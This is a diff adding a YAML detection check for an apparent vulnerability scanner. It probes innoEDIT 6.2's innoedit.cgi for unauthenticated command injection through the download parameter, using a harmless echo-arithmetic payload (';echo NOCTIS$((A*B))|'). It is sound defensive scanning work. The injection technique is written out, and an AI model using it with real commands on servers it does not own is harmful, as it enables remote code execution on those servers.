@@ -1,0 +1,72 @@
+# innoEDIT 6.2 — command execution through innoedit.cgi (download parameter)
+#
+# innoedit.cgi of innoEDIT 6.2 opens the file named by its download parameter with Perl's two-argument open,
+# so a value that starts with ";" and ends with "|" runs a shell command on the server and returns its output,
+# unauthenticated.
+#
+# Detection (benign): GET <dir>/innoedit.cgi?download=;echo NOCTIS$((A*B))| with A and B random, in /innoedit,
+# the web root and /cgi-bin. The reply must contain NOCTIS followed by the product, a value that never appears
+# in the request, so reflecting servers are not reported. QoD 97 (command output). No file is written.
+#
+# Source: OpenVAS/Greenbone NVT 2014/gb_innoEDIT_rce_03_14.nasl (GPL-2.0-only).
+uid: e20bbec6-e666-4871-b882-6cc6969167e0
+name: "innoEDIT innoedit.cgi command execution"
+description: |
+  innoedit.cgi of innoEDIT 6.2 opens the file named by its download parameter with a two-argument open, so a
+  value that starts with a semicolon and ends with a pipe runs a command on the server and returns its output,
+  without authentication.
+
+  The test requests innoedit.cgi in /innoedit, the web root and /cgi-bin with a download value that runs an
+  echo of "NOCTIS" and the product of two random numbers, and reports the finding when the product is in the
+  reply. The product never appears in the request, so a server that reflects the URL is not reported. Nothing
+  is written on the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [innoedit, cgi, command-injection, rce, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/exploits/32226"
+  # OpenVAS/Greenbone NASL 2014/gb_innoEDIT_rce_03_14.nasl (GPL-2.0-only)
+
+steps:
+  - id: expr
+    action: script
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ qs: "download=%3becho%20NOCTIS$((" + a + "*" + b + "))%7c", product: "NOCTIS" + (a * b) }
+    store_as: ex
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["/innoedit", "", "/cgi-bin"]
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/innoedit.cgi?{{ex.qs}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: resp
+
+  - id: report
+    action: match
+    source: resp.banner
+    pattern: "NOCTIS[0-9]+"
+    condition: 'resp.connected && type_of(resp.banner) == "string" && stridx(resp.banner, ex.product) >= 0'
+    on_match:
+      finding:
+        title: "innoEDIT innoedit.cgi command execution"
+        description: "innoedit.cgi ran a command injected through the download parameter: a request that echoed a product of two random numbers got the product back, so any client can run commands as the web server user."
+        remediation: "Remove innoEDIT from reachable servers; the product is unmaintained and has no fix."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "GET {{dir}}/innoedit.cgi?download=;echo ...| returned {{ex.product}}"
+      stop: true
